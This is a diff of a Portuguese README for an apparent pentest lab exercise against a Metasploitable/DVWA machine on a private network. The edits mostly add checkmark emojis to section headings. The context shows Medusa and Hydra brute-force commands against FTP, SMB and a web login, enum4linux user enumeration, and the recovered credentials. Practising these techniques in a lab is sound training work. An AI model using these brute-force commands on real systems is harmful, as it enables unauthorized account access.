@@ -118,7 +118,7 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 12.13 seconds
 ```
 
-Criando wordlists para FTP
+✅ Criando wordlists para FTP
 ```bash
 echo -e "admin\nmsfadmin\nmaria\njoao\nroot" > usuários.txt
 echo -e "123456\npassword\nmsfadmin\nadmin" > senhas.txt
@@ -132,7 +132,7 @@ Saída do comando:
 └─$ echo -e "123456\npassword\nmsfadmin\nadmin" > senhas.txt
 ```
 
-Ataque de força bruta no FTP com Medusa
+✅ Ataque de força bruta no FTP com Medusa
 ```bash
 medusa -h 192.168.56.101 -U usuários.txt -P senhas.txt -M ftp -t 10
 ```
@@ -144,7 +144,7 @@ Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.n
 2026-12-15 03:33:40 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 5, 2 complete) Password: msfadmin (1 of 4 complete)
 2026-12-15 03:33:40 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
 ```
-Conexão via FTP bem-sucedida
+✅ Conexão via FTP bem-sucedida
 ```bash
 ftp 192.168.56.101
 ```
@@ -177,13 +177,13 @@ ftp>
 <img width="787" height="791" alt="Formulário DVWA" src="https://github.com/user-attachments/assets/2ff9d4fa-2a2d-4ef2-8128-1e96e62519d7" />
 
 
-Wordlists
+✅ Wordlists usadas
 ```bash
 echo -e "admin\nmsfadmin\nmaria\njoao\nroot" > usuários.txt
 echo -e "123456\npassword\nmsfadmin\nadmin" > senhas.txt
 ```
 
-Automação de tentativas de login em formulário web (DVWA) com Hydra
+✅ Automação de tentativas de login em formulário web (DVWA) com Hydra
 ```bash
 hydra -L usuários.txt -P senhas.txt 192.168.56.101 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed"
 ```
@@ -200,7 +200,7 @@ Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser
 1 of 1 target successfully completed, 1 valid password found
 Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser-thc/thc-hydra)) finished at 2026-12-15 20:13:46
 ```
-Autenticação no formulário com as credenciais encontradas bem-sucedida
+✅ Autenticação no formulário com as credenciais encontradas
 
 <img width="799" height="804" alt="Acesso DVWA bem sucedido" src="https://github.com/user-attachments/assets/2216e9b9-66eb-4458-b84b-5544622212a4" />
 
@@ -215,7 +215,7 @@ Autenticação no formulário com as credenciais encontradas bem-sucedida
 
 **Evidência:**
 
-Enumeração de usuários e salvando saída em arquivo .txt
+✅ Enumeração de usuários e salvando saída em arquivo .txt
 ```bash
 enum4linux -a 192.168.56.101 | tee enum_users.txt
 ```
@@ -250,7 +250,7 @@ Looking up status of 192.168.56.101
  =======================================( Session Check on 192.168.56.101 )=======================================
 ```
 
-Visualizando arquivo criado com a saída da enumeração
+✅ Visualizando arquivo criado com a saída da enumeração
 ```bash
 less enum_users.txt
 ```
@@ -261,7 +261,7 @@ Saída do comando:
 "enum_users.txt" may be a binary file. See it anyway?
 ```
 
-Lista de usuários encontrados na enumeração:
+✅ Lista de usuários encontrados na enumeração:
 ```text
 user:[games] rid:[0x3f2]
 user:[nobody] rid:[0x1f5]
@@ -302,7 +302,7 @@ ESC[34m ======================================( ESC[0mESC[32mShare Enumeration o
 :
 ```
 
-Criando wordlists para SMB com base nos usuários encontrados
+✅ Criando wordlists para SMB com base nos usuários encontrados
 ```bash
 echo -e "user\nroot\nbackup\nmsfadmin\ngames\nsshd\nsyslog" > smb_usuários.txt
 echo -e "123456\npassword\nadmin\nWelcome123\nmsfadmin" > smb_senhas.txt
@@ -316,7 +316,7 @@ Saída do comando:
 └─$ echo -e "123456\npassword\nadmin\nWelcome123\nmsfadmin" > smb_senhas.txt
 ```
 
-Ataque de força bruta no SMB com Medusa bem-sucedido
+✅ Ataque de força bruta no SMB com Medusa
 ```bash
 medusa -h 192.168.56.101 -U smb_usuários.txt -P smb_senhas.txt -M smbnt -t 2 -T 50
 ```
@@ -328,7 +328,7 @@ Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.n
 2026-12-15 04:14:58 ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
 ```
 
-Listando compartilhamentos SMB com as credenciais encontradas
+✅ Listando compartilhamentos SMB com as credenciais encontradas
 ```bash
 smbclient -L //192.168.56.101 -U msfadmin
 ```
@@ -376,5 +376,3 @@ Reconnecting with SMB1 for workgroup listing.
 - [Documentação do Kali Linux](https://www.kali.org/)
 - [DVWA](http://www.dvwa.co.uk/)
 
-
-https://postimages.org/ colocar images 
